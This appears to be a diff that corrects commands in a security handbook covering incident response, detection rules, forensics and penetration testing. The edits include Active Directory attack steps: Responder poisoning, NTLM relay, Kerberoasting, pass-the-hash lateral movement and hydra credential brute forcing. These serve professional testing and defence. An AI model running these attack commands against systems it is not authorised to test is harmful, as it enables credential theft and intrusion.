@@ -132,7 +132,10 @@ Get-MgAuditLogSignIn -Filter "userPrincipalName eq 'user@domain.com'" | Select-O
 Search-UnifiedAuditLog -StartDate (Get-Date).AddDays(-7) -EndDate (Get-Date) -UserIds user@domain.com
 
 # Mailbox rule changes
-Search-UnifiedAuditLog -UserIds user@domain.com -RecordType ExchangeItem -Operations New-InboxRule | Where-Object {$_.Operations -eq "New-InboxRule"}
+# -StartDate/-EndDate are mandatory for Search-UnifiedAuditLog
+Search-UnifiedAuditLog -StartDate (Get-Date).AddDays(-7) -EndDate (Get-Date) -UserIds user@example.com -Operations New-InboxRule,Set-InboxRule,UpdateInboxRules
+# Per Microsoft Purview audit activities: New-/Set-InboxRule = rules created/modified in Outlook on the web;
+# UpdateInboxRules = rules created, modified, or removed from the Outlook client
 ```
 
 #### Linux Systems
@@ -454,7 +457,7 @@ WHERE query_time > 10
 ORDER BY start_time DESC;
 
 -- Failed authentication attempts
-SELECT * FROM failed_logins 
+SELECT username, COUNT(*) AS failures FROM failed_logins 
 WHERE timestamp > DATE_SUB(NOW(), INTERVAL 24 HOUR)
 GROUP BY username 
 HAVING COUNT(*) > 10;
@@ -497,7 +500,7 @@ nmap -sV -T2 -p 22,80,443,445 target_host -oA service_scan
 enum4linux -a target_host
 smbclient -L //target_host
 smbmap -H target_host
-crackmapexec smb target_host -u '' -p ''
+nxc smb target_host -u '' -p ''   # NetExec (nxc) replaces the archived CrackMapExec
 
 # HTTP/HTTPS enumeration
 nikto -h http://target_host
@@ -540,7 +543,8 @@ gobuster dir -u http://target -w /usr/share/wordlists/dirb/common.txt
 ffuf -u http://target/FUZZ -w wordlist.txt
 
 # Check for default credentials
-hydra -C /usr/share/seclists/Passwords/Default-Credentials/default-credentials.csv target protocol
+# -C expects colon-separated login:pass lines; SecLists default-passwords.csv is comma-separated vendor data
+hydra -C /usr/share/seclists/Passwords/Default-Credentials/ssh-betterdefaultpasslist.txt target ssh
 
 # SQL injection testing
 sqlmap -u "http://target/page?id=1" --dbs
@@ -618,9 +622,13 @@ Report Structure:
 nmap -p 445 --script smb-vuln-ms17-010 target
 
 # Check for BlueKeep (CVE-2019-0708)
+# NOTE: rdp-vuln-ms19-0708 is NOT bundled with Nmap (absent from the Nmap 7.991 script set);
+# it is a third-party NSE script that must be obtained and reviewed separately.
 nmap -p 3389 --script rdp-vuln-ms19-0708 target
 
-# Check for Log4Shell
+# Check for Log4Shell (CVE-2021-44228)
+# NOTE: Nmap does not ship a Log4Shell script; any http-vuln-cve2021-44228/log4shell NSE
+# script is third-party, and reliable detection usually needs an out-of-band callback service.
 nmap -p 8080 --script http-vuln-cve2021-44228 target
 
 # Check for Shellshock
@@ -658,7 +666,7 @@ amass enum -d domain.com
 assetfinder --subs-only domain.com
 
 # DNS reconnaissance
-dig domain.com ANY
+dig domain.com ANY   # many resolvers return minimal ANY answers (RFC 8482); query types individually
 dig domain.com MX
 dig domain.com NS
 host -t ns domain.com
@@ -667,7 +675,7 @@ host -t ns domain.com
 for ip in $(cat ip_list.txt); do host $ip; done
 
 # SSL certificate transparency
-curl -s "https://crt.sh/?q=%.domain.com&output=json" | jq -r '.[].name_value' | sort -u
+curl -s "https://crt.sh/?q=%25.domain.com&output=json" | jq -r '.[].name_value' | sort -u
 
 # Shodan
 shodan search "org:\"Company Name\""
@@ -933,7 +941,7 @@ The fields in this fenced example are **intentional fill-in values**, not comple
 
 # Network discovery
 nmap -sn 192.168.1.0/24
-crackmapexec smb 192.168.1.0/24
+nxc smb 192.168.1.0/24   # NetExec (nxc); CrackMapExec is archived
 
 # Identify Domain Controller
 nmap -p 88,389,636 192.168.1.0/24
@@ -943,24 +951,25 @@ nmap -p 88,389,636 192.168.1.0/24
 ```bash
 # Without credentials
 enum4linux -a dc_ip
-ldapsearch -x -h dc_ip -s base namingcontexts
+ldapsearch -x -H ldap://dc_ip -b "" -s base namingcontexts   # OpenLDAP 2.6 removed -h/-p; use -H URI
 
 # With credentials
-crackmapexec smb dc_ip -u username -p password --users
-crackmapexec smb dc_ip -u username -p password --groups
-crackmapexec smb dc_ip -u username -p password --shares
+nxc smb dc_ip -u username -p password --users
+nxc smb dc_ip -u username -p password --groups
+nxc smb dc_ip -u username -p password --shares
 
 # Bloodhound data collection
-bloodhound-python -d domain.com -u username -p password -ns dc_ip -c all
+# bloodhound-python = legacy BloodHound ingestor; for BloodHound CE use bloodhound-ce-python (same core flags)
+bloodhound-python -d domain.com -u username -p password -ns dc_ip -c All
 ```
 
 ### Phase 3: Credential Harvesting
 ```bash
 # LLMNR/NBT-NS poisoning
-responder -I eth0 -wrf
+responder -I eth0 -v   # Responder 3.2.x has no -r/-f options; add -w only if rogue WPAD is in scope
 
 # SMB relay
-ntlmrelayx.py -tf targets.txt -smb2support
+impacket-ntlmrelayx -tf targets.txt -smb2support   # ntlmrelayx.py outside Kali packaging
 
 # Kerberoasting
 impacket-GetUserSPNs domain.com/username:password -dc-ip dc_ip -request
@@ -972,7 +981,7 @@ impacket-GetNPUsers domain.com/ -usersfile users.txt -dc-ip dc_ip
 ### Phase 4: Lateral Movement
 ```bash
 # Pass the hash
-crackmapexec smb 192.168.1.0/24 -u username -H ntlm_hash --local-auth
+nxc smb 192.168.1.0/24 -u username -H ntlm_hash --local-auth
 
 # PSExec
 impacket-psexec domain/username:password@target_ip
@@ -981,7 +990,7 @@ impacket-psexec domain/username:password@target_ip
 impacket-wmiexec domain/username:password@target_ip
 
 # Check local admin access
-crackmapexec smb 192.168.1.0/24 -u username -p password --local-auth
+nxc smb 192.168.1.0/24 -u username -p password --local-auth
 ```
 
 ### Phase 5: Privilege Escalation
@@ -1043,7 +1052,11 @@ mimikatz # kerberos::golden /user:Administrator /domain:domain.com /sid:S-1-5-21
 #### Port Scanning Detection
 ```text
 # Snort rule
-alert tcp any any -> $HOME_NET any (msg:"Possible Port Scan"; flags:S; threshold: type threshold, track by_src, count 20, seconds 60; sid:1000001;)
+# Snort 3 removed the rule-level "threshold" option (replaced by event_filter); detection_filter works in Snort 2.9 and Snort 3
+# detection_filter requires 20 hits from a source within 60s before the rule is allowed to fire; unlike
+# "threshold type threshold" it does not by itself limit later alerts, so add an event_filter to cap volume.
+# Snort 3 also ships a dedicated port_scan inspector.
+alert tcp any any -> $HOME_NET any (msg:"Possible Port Scan"; flags:S; detection_filter: track by_src, count 20, seconds 60; sid:1000001; rev:2;)
 
 # Investigation
 tcpdump -nn -r pcap_file 'tcp[tcpflags] & tcp-syn != 0'
@@ -1052,10 +1065,12 @@ tcpdump -nn -r pcap_file 'tcp[tcpflags] & tcp-syn != 0'
 #### Brute Force Detection
 ```bash
 # SSH brute force
-grep "Failed password" /var/log/auth.log | awk '{print $11}' | sort | uniq -c | sort -nr
+# Extract the IP by keyword; fixed awk columns shift with 'invalid user' lines and RFC 3339 timestamps
+grep "Failed password" /var/log/auth.log | grep -oE 'from [0-9a-fA-F:.]+' | awk '{print $2}' | sort | uniq -c | sort -nr
 
 # RDP brute force (Windows)
-Get-WinEvent -FilterHashtable @{LogName='Security'; ID=4625} -MaxEvents 1000 | Group-Object -Property Message | Sort-Object Count -Descending | Select-Object -First 20 Count, Name
+# Group by source IpAddress (event 4625 data field index 19) rather than the unique Message text
+Get-WinEvent -FilterHashtable @{LogName='Security'; ID=4625} -MaxEvents 1000 | Group-Object -Property { $_.Properties[19].Value } | Sort-Object Count -Descending | Select-Object -First 20 Count, Name
 
 # Response
 # Block source IP
@@ -1089,7 +1104,9 @@ tshark -r capture.pcap -Y "dns" -T fields -e dns.qry.name | sort | uniq -c | sor
 - Encoded data in HTTP headers
 
 # Beacon detection
-zeek -r capture.pcap protocols/http/detect-web-beaconing.zeek
+# Zeek ships no beaconing script (there is no protocols/http/detect-web-beaconing.zeek);
+# generate conn.log, then analyze connection intervals with a tool such as RITA.
+zeek -r capture.pcap
 
 # Check connections
 netstat -anp | grep ESTABLISHED
@@ -1165,7 +1182,7 @@ exiftool malware.exe
 strings malware.exe | grep -i "http\|ip\|password\|registry"
 
 # PE analysis (Windows executables)
-pefile malware.exe
+python3 -c "import pefile; print(pefile.PE('malware.exe').dump_info())"   # pefile is a Python library, not a CLI
 peframe malware.exe
 
 # Hash calculation
@@ -1179,7 +1196,7 @@ sha256sum malware.exe
 ### Phase 3: Behavioral Analysis (Sandbox)
 ```bash
 # Recommended sandboxes:
-- Cuckoo Sandbox
+- CAPEv2 / Cuckoo3 (Cuckoo Sandbox 2.x is legacy and unmaintained)
 - Any.run
 - Joe Sandbox
 - Hybrid Analysis
@@ -1263,19 +1280,20 @@ Extract and document:
 Get-WinEvent -FilterHashtable @{LogName='Security';ID=4624} | Where-Object {$_.Message -like "*Logon Type:			3*"}
 
 # Admin share access
-Get-WinEvent -FilterHashtable @{LogName='Security';ID=5140} | Where-Object {$_.Message -match '\\\\*\\C\$|\\ADMIN\$'}
+Get-WinEvent -FilterHashtable @{LogName='Security';ID=5140} | Where-Object {$_.Message -match '\\C\$|\\ADMIN\$'}
 
 # Service creation (PSExec indicator)
 Get-WinEvent -FilterHashtable @{LogName='System';ID=7045} | Where-Object {$_.Message -like "*PSEXESVC*"}
 
-# Remote PowerShell
+# PowerShell script block logging (4104; includes remoting activity when enabled)
 Get-WinEvent -FilterHashtable @{LogName='Microsoft-Windows-PowerShell/Operational';ID=4104}
 ```
 
 #### Sysmon Queries
 ```powershell
 # Process creation
-Get-WinEvent -LogName "Microsoft-Windows-Sysmon/Operational" -FilterXPath "*[EventData[Data[@Name='CommandLine'] and (contains(Data,'\\\\'))]]"
+# Event Log XPath has no contains(); filter by ID in XPath and match text in PowerShell
+Get-WinEvent -LogName "Microsoft-Windows-Sysmon/Operational" -FilterXPath "*[System[EventID=1]]" | Where-Object { $_.Message -match 'CommandLine:.*\\\\' }
 
 # Network connections to internal IPs
 Get-WinEvent -LogName "Microsoft-Windows-Sysmon/Operational" | Where-Object {$_.Id -eq 3 -and $_.Message -match "192.168"}
@@ -1321,8 +1339,8 @@ reg query HKCU\Software\Microsoft\Windows\CurrentVersion\Run
 reg query HKLM\Software\Microsoft\Windows\CurrentVersion\RunOnce
 reg query HKCU\Software\Microsoft\Windows\CurrentVersion\RunOnce
 
-# PowerShell profile
-reg query HKCU\Software\Microsoft\Windows\CurrentVersion\Explorer\User Shell Folders
+# Startup folder redirection (User Shell Folders "Startup" value)
+reg query "HKCU\Software\Microsoft\Windows\CurrentVersion\Explorer\User Shell Folders"
 
 # Winlogon
 reg query "HKLM\Software\Microsoft\Windows NT\CurrentVersion\Winlogon"
@@ -1334,9 +1352,9 @@ reg query "HKLM\Software\Microsoft\Windows NT\CurrentVersion\Winlogon"
 schtasks /query /fo LIST /v
 
 # Filter suspicious
-schtasks /query /fo LIST /v | findstr /i "author\|taskname\|command"
+schtasks /query /fo LIST /v | findstr /i /c:"TaskName" /c:"Author" /c:"Task To Run"
 
-# Check for unusual execution times
+# Tasks whose principal is not SYSTEM
 Get-ScheduledTask | Where-Object {$_.Principal.UserId -ne "SYSTEM"}
 ```
 
@@ -1443,12 +1461,12 @@ arp -a                   # ARP cache
 
 # Process Information
 tasklist                 # Running processes
-wmic process list        # Process details
+wmic process list        # Process details (WMIC removed from supported Windows 11; use Get-CimInstance Win32_Process)
 schtasks /query         # Scheduled tasks
 
 # Services
 sc query                 # Service status
-wmic service list brief  # Service details
+wmic service list brief  # Service details (or Get-CimInstance Win32_Service)
 ```
 
 ## Metasploit Quick Reference
@@ -1535,11 +1553,11 @@ LOG_FILE="/var/log/auth.log"
 echo "[*] Analyzing failed SSH logins..."
 
 echo "[*] Top 10 attacking IPs:"
-grep "Failed password" $LOG_FILE | awk '{print $11}' | sort | uniq -c | sort -nr | head -10
+grep "Failed password" $LOG_FILE | grep -oE 'from [0-9a-fA-F:.]+' | awk '{print $2}' | sort | uniq -c | sort -nr | head -10
 
 echo ""
 echo "[*] Top 10 targeted usernames:"
-grep "Failed password" $LOG_FILE | awk '{print $9}' | sort | uniq -c | sort -nr | head -10
+grep "Failed password" $LOG_FILE | grep -oE 'for (invalid user )?[^ ]+' | awk '{print $NF}' | sort | uniq -c | sort -nr | head -10
 
 echo ""
 echo "[*] Failed login timeline (last 24 hours):"
